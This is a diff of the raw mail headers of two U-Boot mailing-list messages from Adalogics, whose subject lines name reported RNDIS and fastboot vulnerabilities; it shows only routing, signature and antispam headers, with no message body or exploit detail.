@@ -1,29 +1,29 @@
-Received: from smtp1.osuosl.org (smtp1.osuosl.org [140.211.166.138])
+Received: from smtp4.osuosl.org (smtp4.osuosl.org [140.211.166.137])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 9A5A3606A31D
-	for <u-boot@archiver.kernel.org>; Wed, 16 Dec 2026 11:31:36 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 2D499606A31D
+	for <u-boot@archiver.kernel.org>; Wed, 16 Dec 2026 11:31:37 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=lists.u-boot-project.org header.i=@lists.u-boot-project.org header.a=rsa-sha256 header.s=default header.b=KZtBL7xk;
-	dkim=pass (1024-bit key, unprotected) header.d=ADALogics2.onmicrosoft.com header.i=@ADALogics2.onmicrosoft.com header.a=rsa-sha256 header.s=selector2-ADALogics2-onmicrosoft-com header.b=X0fmaX0W
+	dkim=pass (2048-bit key) header.d=lists.u-boot-project.org header.i=@lists.u-boot-project.org header.a=rsa-sha256 header.s=default header.b=KZfp7iOz;
+	dkim=pass (1024-bit key) header.d=ADALogics2.onmicrosoft.com header.i=@ADALogics2.onmicrosoft.com header.a=rsa-sha256 header.s=selector2-ADALogics2-onmicrosoft-com header.b=Tbu+gsDv
 Received: from localhost (localhost [127.0.0.1])
-	by smtp1.osuosl.org (Postfix) with ESMTP id 6FFE080E21;
-	Wed, 16 Dec 2026 11:31:36 +0000 (UTC)
+	by smtp4.osuosl.org (Postfix) with ESMTP id 00DDC40EC4;
+	Wed, 16 Dec 2026 11:31:37 +0000 (UTC)
 X-Virus-Scanned: amavis at osuosl.org
-Received: from smtp1.osuosl.org ([127.0.0.1])
- by localhost (smtp1.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
- id mnjLd3J19pzP; Wed, 16 Dec 2026 11:31:35 +0000 (UTC)
-ARC-Filter: OpenARC Filter v1.3.2 smtp1.osuosl.org C93AB80CEE
-Authentication-Results: smtp1.osuosl.org; arc=none smtp.remote-ip=140.211.166.142
-ARC-Seal: i=1; d=osuosl.org; s=arc; a=rsa-sha256; cv=none; t=1797420695;
-	b=V5QAAeRhr/U3p/6GU1H5yDISS0aFGjsaL8OUILq7OM/e9nbm/msDWOopXuxIWm7RrQ26
-	 A/d9PBEr8I1vKVIUKqDAZdlmzwfESokHOoNDRiVCKDQIWTkTi97qBC85+MQ82Ph0ZOK/7
-	 GHvBTQmnue0+xUQ1kZAM2EOmHE8z5XxEJ/TEQOh5Lr6lJn1MNfWY6+0MwZ9yu5GsY2PnC
-	 S3RvFFVv+1PE/NbSa+cX7T0lC9VikShmWlxPOJ+4m0ANZ/DS62HscROe9DD6/dzYgZNqd
-	 w0R6YnslNfSl9QbQ80jEsoSNnEwLfl73QvS+pxZbda6Qh4ZvkZVJjKt4fLhlQ30v5Pg==
+Received: from smtp4.osuosl.org ([127.0.0.1])
+ by localhost (smtp4.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
+ id k3u61mmXY7Xk; Wed, 16 Dec 2026 11:31:33 +0000 (UTC)
+ARC-Filter: OpenARC Filter v1.3.2 smtp4.osuosl.org 1FE2B40F35
+Authentication-Results: smtp4.osuosl.org; arc=none smtp.remote-ip=140.211.166.142
+ARC-Seal: i=1; d=osuosl.org; s=arc; a=rsa-sha256; cv=none; t=1797420693;
+	b=QPH9eHWpJK8B78/XDRdu0na/uDp8XEvPhAF1dPs3AN6s7c3oxg9J+rST+HNjRVpVtZw+
+	 6hZGETB3HtyHsISBFglz7NdrUwuOTYJDy6O5tpYvTXEEB9TcLtGypL98YrW/aqqwVr7tV
+	 WTIJNOMjw3Kx2xMVyygxWldP+H5OJNZ6qpJ8NW1I+jHD+BmvWSR+dyxf5cLeaGNcs2Bb/
+	 U/vzCDjEgsuQ+w5KD6pE32L9mnzh8el48DcKa4XhS69uNo7jwOmSzFWQS+anf0Vpk3VSn
+	 NYu1wQ9/uuZxiyWsdkQIiPqmGovNjyCX/vgsJvRtIhBh1yrBQ9uzDLzJfDJwzjGIsLA==
 ARC-Message-Signature: i=1; d=osuosl.org; s=arc; a=rsa-sha256;
-	c=relaxed/relaxed; t=1797420695;
+	c=relaxed/relaxed; t=1797420693;
 	h=X-Comment:DKIM-Signature:X-Original-To:Delivered-To:Received:
 	 Received:X-Virus-Scanned:X-Spam-Flag:X-Spam-Score:X-Spam-Level:
 	 X-Spam-Status:Received:ARC-Filter:Received-SPF:Received:
@@ -48,41 +48,43 @@ ARC-Message-Signature: i=1; d=osuosl.org; s=arc; a=rsa-sha256;
 	 X-Mailman-Approved-At:X-BeenThere:X-Mailman-Version:Precedence:
 	 List-Id:List-Unsubscribe:List-Archive:List-Post:List-Help:
 	 List-Subscribe:Errors-To;
-	bh=J9e27DOV2qY0Fh1bb0JyvFHn25cK4nQVYDkYzXab0C8=;
-	b=o7ErZpr04Y2U6QMYuADUANwSdpYGdqojHGoLoQdfkmBNiIXJCG6nFvx4erQMJev2k4kl
-	 TOSVVtzHUDskLCYkC2oLOzr/qCg1YSOtDoVC9HpuxJPGcRgxcqtp8XNLMu/U9nKhSrM7O
-	 JO6lxwlQXTKfqWsHUpTaSjjVPTisvMKiFQ+nSBAaYPCyvTj893CF8hXqI5D9MqBOMZhJw
-	 pYycfoApZSJ76oD+HsMvJhKhGWwsF5vIKaJ1OGLucEK/NvLx2sJtYxVrBxhX4mAyT5QMt
-	 /TosLGSe7tMVfFC6YKuK4qHpA6HinlTP2eRfG4B4+XqL3QCWl+/HjBdYipOEIYWDI1w==
-ARC-Authentication-Results: i=1; smtp1.osuosl.org; 
+	bh=5eSkhegaKbSXyGRZClAqKi26p85/LM+FAXaj0A5Qp9Q=;
+	b=MqBkcqFBhtUjShwigbqD0Oi9WskX6QYJFQoN3n1d6i7wKytOH/JrX8t775/fQZHLH8G+
+	 Owcj+YAIkZ3hW6swxl65zmh5oxo+WfvxmlAJjX+2YTCfI/U2vxbXlXyyos8qTuq7NcgZC
+	 hDuVK/M/jKAgqszDZIMXgnpV5jSfyJZ2RI9zt1jBHVUZXFY3oHtR03X2rjt6gZ1oSNhzA
+	 3K/o6zWqcGoeZH13jnUYlckqRINPsjl26MVjIXR7IFQhCfr04Qi7cAQ8PU5m4DkJntYhQ
+	 YAUrho05efDICy16wtWCWV0Bi0EZpNMOeVtJb3h5zMCvjB4jvmGlNAaYqZ52oNzlS1A==
+ARC-Authentication-Results: i=1; smtp4.osuosl.org; 
+	dmarc=none header.from=Adalogics.com;
+	dkim=pass header.d=ADALogics2.onmicrosoft.com header.i=@ADALogics2.onmicrosoft.com header.a=rsa-sha256 header.s=selector2-ADALogics2-onmicrosoft-com header.b=Tbu+gsDv;
 	arc=none smtp.remote-ip=140.211.166.142
 X-Comment: SPF check N/A for local connections - client-ip=140.211.166.142; helo=lists1.osuosl.org; envelope-from=u-boot-bounces@lists.u-boot-project.org; receiver=<UNKNOWN> 
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-	d=lists.u-boot-project.org; s=default; t=1797420694;
-	bh=J9e27DOV2qY0Fh1bb0JyvFHn25cK4nQVYDkYzXab0C8=;
+	d=lists.u-boot-project.org; s=default; t=1797420693;
+	bh=5eSkhegaKbSXyGRZClAqKi26p85/LM+FAXaj0A5Qp9Q=;
 	h=From:To:CC:Subject:Date:List-Id:List-Unsubscribe:List-Archive:
 	 List-Post:List-Help:List-Subscribe:From;
-	b=KZtBL7xkfJWssqVDq1L1+kNA4cLT5Yq9uCw490ovRQtSnpW6YwuEZFnVerJB8HzpR
-	 wMmSyGBMJgmGsVvsTiOtetHpUqiE0dTcAfjL4Z8+6LDzdRpGpzaoQUXmegrR8HZfIR
-	 vmfC31xAFlfW3WqHC1WaJiXRb6xv0/UT8ZpDTAOCwIngFm+DsTBj/wvVI0WXMMkI4r
-	 6t55lwl5O6Mw0Mz+lM0Urg/CwLjXEwaeJx3p45VhjrpRrevazgftPoVLiP/CCJqkSW
-	 bj1oAn/qNRnOjUXlQ97fW1P6MGMr85QFO1yFJbf4hIr4fRZoQ51jZGeAgg8De3jiDE
-	 p/kksZF7rqzew==
+	b=KZfp7iOzg3V7k6GrmV3/VNrGaKjUdnN6WnUGNYPvqxsy/lpQvyFPbNkRbN8ndqCCG
+	 3QBrbT50oFZeM39liIgiWahKsETnuHJjb7d7wPyOVo6AFs6OuvH7jjy/OjA1Q33oB2
+	 JMCdUpvegATTGpT16sen9cMaqdXkwkLtvZu9NfnNSz2krap8DLcLFjXtLjpj35/Efo
+	 l8fYJ+4Rq5FWvuJfe5cySGFdIhVdstxi+6TOEDhKBUXoq5YtqvM0FlhlGY32cRiAk8
+	 5JascFkUxNhG4jVnG48gXFuGwVPlrSivw/yI8Hv6QgGbRfYJZj7vRIr59OM99DXLGb
+	 Rca0ZB37ovS3Q==
 Received: from lists1.osuosl.org (lists1.osuosl.org [140.211.166.142])
-	by smtp1.osuosl.org (Postfix) with ESMTP id C93AB80CEE;
-	Wed, 16 Dec 2026 11:31:34 +0000 (UTC)
-Received: from smtp4.osuosl.org (smtp4.osuosl.org [IPv6:2605:bc80:3010::137])
- by lists1.osuosl.org (Postfix) with ESMTP id F1ED31A6
- for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:19:14 +0000 (UTC)
+	by smtp4.osuosl.org (Postfix) with ESMTP id 1FE2B40F35;
+	Wed, 16 Dec 2026 11:31:33 +0000 (UTC)
+Received: from smtp4.osuosl.org (smtp4.osuosl.org [140.211.166.137])
+ by lists1.osuosl.org (Postfix) with ESMTP id BCC72111
+ for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:14:56 +0000 (UTC)
 Received: from localhost (localhost [127.0.0.1])
- by smtp4.osuosl.org (Postfix) with ESMTP id E154440DB1
- for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:19:14 +0000 (UTC)
+ by smtp4.osuosl.org (Postfix) with ESMTP id AC4B040DB8
+ for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:14:56 +0000 (UTC)
 X-Virus-Scanned: amavis at osuosl.org
 Received: from smtp4.osuosl.org ([127.0.0.1])
  by localhost (smtp4.osuosl.org [127.0.0.1]) (amavis, port 10024) with ESMTP
- id gog3SmugROo2 for <u-boot@lists.u-boot-project.org>;
- Wed, 16 Dec 2026 09:19:13 +0000 (UTC)
-ARC-Filter: OpenARC Filter v1.3.2 smtp4.osuosl.org B72A540DFA
+ id PW1hdIFcHJML for <u-boot@lists.u-boot-project.org>;
+ Wed, 16 Dec 2026 09:14:55 +0000 (UTC)
+ARC-Filter: OpenARC Filter v1.3.2 smtp4.osuosl.org 6218A40DB1
 Authentication-Results: smtp4.osuosl.org; arc=pass header.oldest-pass=0
  smtp.remote-ip="2a01:111:f403:c206::1"
 Received-SPF: Pass (mailfrom) identity=mailfrom;
@@ -91,43 +93,42 @@ Received-SPF: Pass (mailfrom) identity=mailfrom;
  envelope-from=stephan@adalogics.com; receiver=<UNKNOWN> 
 Authentication-Results: smtp4.osuosl.org;
  dmarc=none (p=none dis=none) header.from=Adalogics.com
-Authentication-Results: smtp4.osuosl.org;
- dkim=pass (1024-bit key) header.d=ADALogics2.onmicrosoft.com
+Authentication-Results: smtp4.osuosl.org; dkim=pass (1024-bit key,
+ unprotected) header.d=ADALogics2.onmicrosoft.com
  header.i=@ADALogics2.onmicrosoft.com header.a=rsa-sha256
- header.s=selector2-ADALogics2-onmicrosoft-com header.b=X0fmaX0W
+ header.s=selector2-ADALogics2-onmicrosoft-com header.b=Tbu+gsDv
 Received: from CWXP265CU008.outbound.protection.outlook.com
  (mail-ukwestazlp170100001.outbound.protection.outlook.com
  [IPv6:2a01:111:f403:c206::1])
- by smtp4.osuosl.org (Postfix) with ESMTPS id B72A540DFA
- for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:19:12 +0000 (UTC)
+ by smtp4.osuosl.org (Postfix) with ESMTPS id 6218A40DB1
+ for <u-boot@lists.u-boot-project.org>; Wed, 16 Dec 2026 09:14:53 +0000 (UTC)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
  d=ADALogics2.onmicrosoft.com; s=selector2-ADALogics2-onmicrosoft-com;
  h=From:Date:Subject:Message-ID:Content-Type:MIME-Version:X-MS-Exchange-SenderADCheck;
- bh=J9e27DOV2qY0Fh1bb0JyvFHn25cK4nQVYDkYzXab0C8=;
- b=X0fmaX0WvPXwodpt2gisp4Pl+wS7lyg7VM/7fsyBtZOH8zlZ8hY/jy0J9hVT7fLZbMyD+H3t5fDUcpR4MG3j7CYN7qvkZShfO8Z1U7Vl7JseT8mMG20E5yfWhEh5dwClNwWujaeqIticKsbg/WuKKtw0yuojh9N6Oh3ay+OMsYM=
+ bh=5eSkhegaKbSXyGRZClAqKi26p85/LM+FAXaj0A5Qp9Q=;
+ b=Tbu+gsDv2HPVacxlZ8Bq9Zk17RrwskKl8eYvAScth1hjSR0OVF+ehuEYe/H2ohj3y2Wqgz87Mlwj2XBJMWM+4BuwjY1U5baUMgvpw1tA7OTvO9yIjdLUP3w8RUTUX39yuzL1E6mo5uyj4kIiy8FSswYfgqnCvkxfZbW30aQnPlI=
 Received: from LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM (2603:10a6:600:da::18)
  by CW1P123MB7904.GBRP123.PROD.OUTLOOK.COM (2603:10a6:400:249::19) with
  Microsoft SMTP Server (version=TLS1_2,
  cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id 15.21.709.15; Wed, 16 Dec
- 2026 09:19:07 +0000
+ 2026 09:14:47 +0000
 Received: from LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM
  ([fe80::4fc6:6155:6a5b:ab31]) by LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM
  ([fe80::4fc6:6155:6a5b:ab31%6]) with mapi id 15.21.0709.014; Wed, 16 Dec 2026
- 09:19:07 +0000
+ 09:14:47 +0000
 From: Stephan Lipp <Stephan@Adalogics.com>
 To: "u-boot@lists.u-boot-project.org" <u-boot@lists.u-boot-project.org>
 CC: David Korczynski <David@Adalogics.com>, Adam Korczynski
  <Adam@Adalogics.com>, Security-cvd <security-cvd@anthropic.com>,
- "lukma@nabladev.com" <lukma@nabladev.com>, "mkorpershoek@kernel.org"
- <mkorpershoek@kernel.org>, "marek.vasut+usb@mailbox.org"
- <marek.vasut+usb@mailbox.org>, "trini@konsulko.com" <trini@konsulko.com>
-Subject: U-Boot: RNDIS gadget trusts host DataLength, unbounded memmove into
- .bss (ANT-2026-KBF66K68)
-Thread-Topic: U-Boot: RNDIS gadget trusts host DataLength, unbounded memmove
- into .bss (ANT-2026-KBF66K68)
-Thread-Index: AQHdjT5MvrtTksRyIEub6WIQO65yKw==
-Date: Wed, 16 Dec 2026 09:19:06 +0000
-Message-ID: <LNXP123MB207580762F27B38A4623DCB5B95E2@LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM>
+ "mkorpershoek@kernel.org" <mkorpershoek@kernel.org>, "glaroque@baylibre.com"
+ <glaroque@baylibre.com>, "trini@konsulko.com" <trini@konsulko.com>
+Subject: fastboot `oem partconf`/`oem bootbus` command injection via
+ unsanitized parameter (ANT-2026-CB03SYXD)
+Thread-Topic: fastboot `oem partconf`/`oem bootbus` command injection via
+ unsanitized parameter (ANT-2026-CB03SYXD)
+Thread-Index: AQHdjT2wotuymg3ixEukId+cJFAbnw==
+Date: Wed, 16 Dec 2026 09:14:47 +0000
+Message-ID: <LNXP123MB2075EFBF7A95E39FFD159BD6B95E2@LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM>
 Accept-Language: de-DE, en-US
 Content-Language: de-DE
 X-MS-Has-Attach: yes
@@ -137,64 +138,70 @@ authentication-results: mx.microsoft.com 1; dkim=none (message not signed)
  header.d=none;dmarc=none action=none header.from=Adalogics.com;
 x-ms-publictraffictype: Email
 x-ms-traffictypediagnostic: LNXP123MB2075:EE_|CW1P123MB7904:EE_
-x-ms-office365-filtering-correlation-id: d9096779-6199-47e6-531d-08df5b55a2c2
+x-ms-office365-filtering-correlation-id: a59855b6-0d74-481f-2d9d-08df5b5507df
 x-ms-exchange-senderadcheck: 1
 x-ms-exchange-antispam-relay: 0
 x-microsoft-antispam: BCL:0;
- ARA:13230040|10070799003|6049299003|376014|1800799024|23010399003|366016|261009221227099003|5023799004|8096899003|56012099006|261009223327099003|261009223027099003|261009220027099003|6133799003|4053099003|261009221727099003|38070700021|18002099003|261102123227099003|261028144727099003|261022105027099003|261021123027099003|261022075727099003|261026121527099003|261021121427099003|261026140227099003|10067099003;
-x-microsoft-antispam-message-info: +hGs19kaLOIwz5FztZZBv+ejTTsa6qDSMMM1uVL6/etE7IeDiDyYMe5ESJPl3VPmJj4RQl6RIO4J953LZLhNWdbNlOycmOR0t1FMzc0VK9JbyDDr5AAgPCBhb5qkgESV6cUK6TynvvRThCbBimqeAQzCjf+UogAkdFMNBHJfzSmpIwsDbZ+OS9ZSc0YM4CjfUFc7k08X+OEPf8oCvMJ675cgYFdJ+1b8+DS/5e4ikerbnIzzG2JtVngDqozfrT/aR4EJ4XxoC2dwwhcE+XCgIH/movytlwt2bFVZVnOvYT/2JZAIzbPARZnnUIgSmVMk+9Gbx8StgVwD5wnAneVihaRB2tiwt/+bQfPu50qYm5R6LY9wzaC7TkRBxwwS+RZiUpvhGMtb6vgS9fBCc4oR+iMPzLJXe39WN2C5hF7ZAlXf5HkQNu0s3i+/i2+nvjRP8nCW3ROgaem96kWYpsqFU7N3g7iCo41WSqifwZpEGU2cf0LeGqM5SsGoPOtPcu/c6norhynTPEpBWvMwf81WO/GTs0JI+2fxuygC0JGByNJCfBKsKtiwnCe/RgkDqtN9OlAcROPiSwSZP3XYQQwzsAHzhDig52yygYBcaF2xY7QjYFx9sGrayj1vdCcEo6gm
-x-forefront-antispam-report: CIP:255.255.255.255; CTRY:; LANG:en; SCL:1; SRV:;
- IPV:NLI; SFV:NSPM; H:LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM; PTR:; CAT:NONE;
- SFS:(13230040)(10070799003)(6049299003)(376014)(1800799024)(23010399003)(366016)(261009221227099003)(5023799004)(8096899003)(56012099006)(261009223327099003)(261009223027099003)(261009220027099003)(6133799003)(4053099003)(261009221727099003)(38070700021)(18002099003)(261102123227099003)(261028144727099003)(261022105027099003)(261021123027099003)(261022075727099003)(261026121527099003)(261021121427099003)(261026140227099003)(10067099003);
+ ARA:13230040|10070799003|6049299003|376014|1800799024|23010399003|366016|261009221227099003|5023799004|8096899003|56012099006|261009223327099003|261009223027099003|261009220027099003|6133799003|3023799007|4053099003|261009221727099003|38070700021|18002099003|261102123227099003|261028144727099003|261022105027099003|261021123027099003|261022075727099003|261026121527099003|261021121427099003|261026140227099003|10067099003;
+x-microsoft-antispam-message-info: 7bBVMh4GbrnyhfhEjghb3S18JC958S8utn3FKySKi+Tc1vwR/cUeu4lkAxTQusHNXW9J0tsg0+h9ZFS+8zJWYiOsvN4V3RYOb6vFnXAkyDLbXhbiL8qvPiefNMtN5EYkp1tb7fBjQuaRaUVzdPn/RnATMnKbiim7RR1MaFYCMDzLYIlEyUc5V8BymepELyBgpzLE/hLN0Hg20wqD6vHLQUkAkINwXT17V9Gazb242yIH5q4drUQXDo10HC9sxJBmd4E6aWdVCnKIvGuZD/wkPsa9VluvC5RzwnqiDk1c2mE4RgLTsR/+CYy0GPynDPoyvPaApejVlfUjlEzgJQ1Vj7KvqKHuLPs6lZ2ZCqh4xb9JFei12gPXSGVnK3LU59nzGx59Dxoyg8hbVHGyUL0bUVz1aEAijD9e5FV3Q2oJA1sHTL/FmcvDGR0w+zMq3mZK7OZZZ51053GGbtWqAboxZ3n46Vsmze8lLPrMq+l1yhgI03xqYOO7osxX5hSrOoJszh7tGU2qMrGv99HnIW2v+aRvrxYDCty/iKeKs7eZVsggiI9KvBr4jbya2FDDdP7/cIXcL8RojyI5NainQnsE+2DV1jkePmN10SzuAb7FBCTW7dfgdVM/JioL05RE+Lqw
+x-forefront-antispam-report: CIP:255.255.255.255; CTRY:; LANG:zh-tw; SCL:1;
+ SRV:; IPV:NLI; SFV:NSPM; H:LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM; PTR:;
+ CAT:NONE;
+ SFS:(13230040)(10070799003)(6049299003)(376014)(1800799024)(23010399003)(366016)(261009221227099003)(5023799004)(8096899003)(56012099006)(261009223327099003)(261009223027099003)(261009220027099003)(6133799003)(3023799007)(4053099003)(261009221727099003)(38070700021)(18002099003)(261102123227099003)(261028144727099003)(261022105027099003)(261021123027099003)(261022075727099003)(261026121527099003)(261021121427099003)(261026140227099003)(10067099003);
  DIR:OUT; SFP:1102; 
 x-ms-exchange-antispam-messagedata-chunkcount: 2
-x-ms-exchange-antispam-messagedata-0: =?Windows-1252?Q?2cDQclv/uv8oFeYjRWj1hSnpcm1VzCUZEVGk7Dszu9qMPbYxFf+RUMyv?=
- =?Windows-1252?Q?deZV/9A2aez5RtgC58ZcbJfFw2pYyab/0fF+cxbZgE449YYTrsQlMljx?=
- =?Windows-1252?Q?NnO8XroI69R/uZzs6TgFvfqua8B6hWzjSmnoRTygVeabHyHW9TCystYI?=
- =?Windows-1252?Q?20SaDA8hP7SzAraiVagzzymo1LSHfKwPVqr2rEVJG1s+Rj+R+DsmWERW?=
- =?Windows-1252?Q?9nmR0kTUf+4tJVWwHxgK47bSO9oR+4g/Q+E0I/SdjBDwn9ywmiY6bxca?=
- =?Windows-1252?Q?8IWO5yYpJ43F3jqAlqrWRKDIpKJrMqY3a7ijT/rNhhSlMu3KOLsTgWL+?=
- =?Windows-1252?Q?kknDqN233MZR8X+dkAw6CbjQpeGLStiAYuagYR18qn3ahKg+Omrn9Fm0?=
- =?Windows-1252?Q?oHlRAnvVQRmqIlxWD27hgg/PleIhk1XiJ4JVudVys8ZgiHnybT70/wb2?=
- =?Windows-1252?Q?uAaBlK2RVarYbJZ7wbJlA1EbDESWYQP4sbeTfeXJCAqFi/6QrsEWYFFd?=
- =?Windows-1252?Q?ECckFQj3jSb4lFuxN1Lx0eh/Fhl+odcHxrxJrjh8mqvDyTnu0sKqen4H?=
- =?Windows-1252?Q?VxKF0c/8yDSNC1L9OfrpGahimA0b9Wp9x9ogYuetUEOLOnQnkm9cbNuZ?=
- =?Windows-1252?Q?iVvWeYyk4Z+a8QbP80Jh8BGErb50gp36eLEPqK1DfK76jwiDBk/HMGwB?=
- =?Windows-1252?Q?iCW5UPG/TAEaA106+nEm6566ZlMq6tkGWf3ODxtUmAT3tNTrKghoweba?=
- =?Windows-1252?Q?pXGAwG+qCXrRXmssdtzEqrJune5jTRrT+txl1e6tKLdxXphjo78ppZdX?=
- =?Windows-1252?Q?a06z/DREL5A3FZKfp7Wv+7xw8YE4NFqr2/QqcWeWyNgJFSXmyH65iP0x?=
- =?Windows-1252?Q?VIC9iNE+zqtRxkBktkI9DDXUA/GL/fePCly2or0ZCucUA3p6tkGNmHIS?=
- =?Windows-1252?Q?/7wco64BwiaEW+jUHAo8CHB/0dfNfRPU+W3FOrD5bKAyCECQ14/OtLFX?=
- =?Windows-1252?Q?jNjhIT5ifrhqIelziMmkXpur2NxpTCIr8SK5HgUyaddqKnRQ9VRv9B4L?=
- =?Windows-1252?Q?FDBflg03wNVqhpJbK46U0OJLYJlHubBH2jBf07bLGzLxjyhS2keVo1OB?=
- =?Windows-1252?Q?UsMsdcz4fnMQ9kYTs0Io4uKakkQFrmCNJCwqPTUGazD6nBsnBBB8HzT/?=
- =?Windows-1252?Q?35gqBe/bbj+9DVcGZirG12cMSRCn7so5MMgTq2sNJV9tXzs+uqvIqdXN?=
- =?Windows-1252?Q?Ndm0eBkn9gv5FzzSdwXE+VuqJJPVnRdWmO2EZD+pKiNYk8oI10jjkPtL?=
- =?Windows-1252?Q?b1yplFv7ILOpE+lQxtat6pn0h/8tf8V8YjiM6CYOfd8KtLuZNiOzzrSY?=
- =?Windows-1252?Q?EuV//JvkkelX0UCmumMamZklNf3S6ATOSFmbKwLuG1DMJrsgc5QAaM6g?=
- =?Windows-1252?Q?exSmhPSUv65VEKwvDdtEsV/Ecsljuaor+fDo6RV/cX7ct3G32UH402EP?=
- =?Windows-1252?Q?OItzEY0BrQoDJ2SAZuqc32RqcV5OdqF7bazITySetHLMmNrH5q4AJNb8?=
- =?Windows-1252?Q?NBNe+dfMUXVxirs8jC4siol1TN/IWFimjNQtdb0DfC8yMhFwA2TqeT5a?=
- =?Windows-1252?Q?uax69jyEcODj+s/wuxSjVt+/fGoomjVQwiqDaxkrmheV1hSX2KlYJNGj?=
- =?Windows-1252?Q?P6mDYN5f+1Ca/durzg4+lpqr9ABWnas02ob324TeWwHUpOwWAfJHdMAY?=
- =?Windows-1252?Q?KOJ2ncrAuK9CTg1Zg9tzzOSpyitM7HiKgSHsLu4aQSipTOyv8u4mTppt?=
- =?Windows-1252?Q?41xNlmjkowpl5XCE+dBp5PQUQihaDfegNroFtkVX6vW7gNdBPJw6rWix?=
- =?Windows-1252?Q?GOoE13m7FpCfRE+E53/kPDYFIlpnZHeYfJZGUdhc1h/+rvGYQoBzGlyc?=
- =?Windows-1252?Q?ak/tMBjJ?=
-x-ms-exchange-antispam-messagedata-1: qLncscZHdYW38g==
+x-ms-exchange-antispam-messagedata-0: =?big5?B?VFZGQTB4UjNWMzZmV1YxWS9idktrUkc0T3k3R05iWVVaUXlJdmdpWk9WVU9JMXZW?=
+ =?big5?B?U2pJaTl5T3lJQkREbmEwWldUeDdjTVhOMWF3TStkcnJKTCtENnpSUFhhanozZy9s?=
+ =?big5?B?RElzVjlTWmpXZXJVOGloTWVCY2xmVENBb29ucGtQRSs4NGJUOTB2c1FXZ1RWenM4?=
+ =?big5?B?MHU2MEZzZHFHRFdINGIvZng4YUZYTjhMWmN4TVE0cXdIQ2dxRFQvTE9EeWNZRDFq?=
+ =?big5?B?OUFDS0JWNWpBOTlYMDAyNDJveXozQURraG9YTWpVQnEydWZEQ2szTEUvcGVWUmxY?=
+ =?big5?B?MUh0Z2ZVUHBuRUR4VU9rR3dTb0xDTm50dFArSDFpQjEzZnNwd1JVREJseUdrdzVH?=
+ =?big5?B?dUsvaTR5SDRPNU5NU3pHT2VWTkpDdVNnakJteW9zZGdYNk5VNi9lZFFUWmNwR0Zy?=
+ =?big5?B?eG43UllBYzk2UitueVNHM241N1g5MVlnc1dUMHJESU10Sm9FT0hrMW11OXByNlEy?=
+ =?big5?B?dnFGdHN0VzJKazUvV3lYdkQ2cHliZUl6dTZTVE53YWIzZ2NkR2xjaGFmTlhrZHpN?=
+ =?big5?B?NGtzZmdKSTliaG0ra1c5SXBJM0Z4bi9kR1dXcFVySWJBSEh5Z0FVWCtqYXNTczJJ?=
+ =?big5?B?VU94MGtYa2hRSndaaThEaW9ERW9DQ2VhMUJ2V2s2LzN1ci9hVXdpQ1pGTE5GaFNk?=
+ =?big5?B?bk52dXFEWGlhYUNjT0g2T3h5WnhrakhwOGNRbmFqc3BaaWdaODRRck1MMWRscmFi?=
+ =?big5?B?Qm8yMjNsMWMrb3lJM0NyU2gvYzJNUmpmdmJ3T2kvVWFyRTdzWVdzb2tLOEFOMFBQ?=
+ =?big5?B?WnVTbnJjeU0vWTF5c0JtZFkxdmhncFJRd01RbEdyS1lsQ2FFenZEeDFmOUZweUZ1?=
+ =?big5?B?TlhkMUlHdHB6NXJsYXo2d0tCVGF6RE9pOEtxTkRFcndXQVhpOEljQTAzMWZkTzcr?=
+ =?big5?B?THFPWXBicEJNR1hwQ2dJaDZqalZHVFl5Y0tHa1p6cHhZaUt0OFdyTzE4Z0F3NlFL?=
+ =?big5?B?aEcxMzRjeHAzL3hlQUVKZnBFOEc3WnU1TzB3SVFpMzYranhRZW11U1FwalBLUXlG?=
+ =?big5?B?UUpuMVpHWTR0aEMvNmF1SWp0Mmk2ZE9Bc2NQaDNrWWJEZm12clh5UUh2WTYwQitQ?=
+ =?big5?B?ZzV5LzFTaENBM2E4UWpWeVpNRzVrVFBvc1JaVXMyWWFOcXhLb1RPVWV3RnlSckJq?=
+ =?big5?B?WktNY0d2ZGphRWhWTGxxbVFZSHZmTXFPZmFDM251a0JiaVVWR2EvNUQ4N3BxTy9z?=
+ =?big5?B?TWg4OHkzOUVFUDM4ait4czM2aTFtSjF1WXE3aUhRL0w2cUNGclBjYzNKREVBWnZR?=
+ =?big5?B?RXNaU1Nhd0ZLYVl4TFZlYWRJcFlOY3F1ZkU5WU9HTXhXZEJPWjdVVGNIV3M2RTh1?=
+ =?big5?B?SEJaWkFSWTFmOFpWam41U2pheVd0SEUzN2hyb0I2TjQ1eDAxdWxhcTlEcDB6SmhG?=
+ =?big5?B?Ym9FTjVCNU9VckR6T2lIODhibzNYK0J5TmVrWnBtUU9KQ2gvQm5rK0NTUExMTm5T?=
+ =?big5?B?MlNtdldtVXl2RmdxVEhETW1zUk9rUThGa2IraFNzNk9rdmU5NWUrbmsxRVRieU9L?=
+ =?big5?B?cS9LS2V2MFlSWU1sejcwME9LWmFveXBWZVlIOWlndEdYeEpIR2ZhTjFhbHY2R2Jy?=
+ =?big5?B?WUxacksySnhkZCtHdW5GTU4xb3NXS2hneXdlTXYza3dZNFpvb0I3RFpwVk9sQ3c0?=
+ =?big5?B?R0NiSmdTd01lb2ZJWWdKeDQ0TVdlb3VPS21sRktEV2JFa1Z1bTlkb3FDSFZrVytx?=
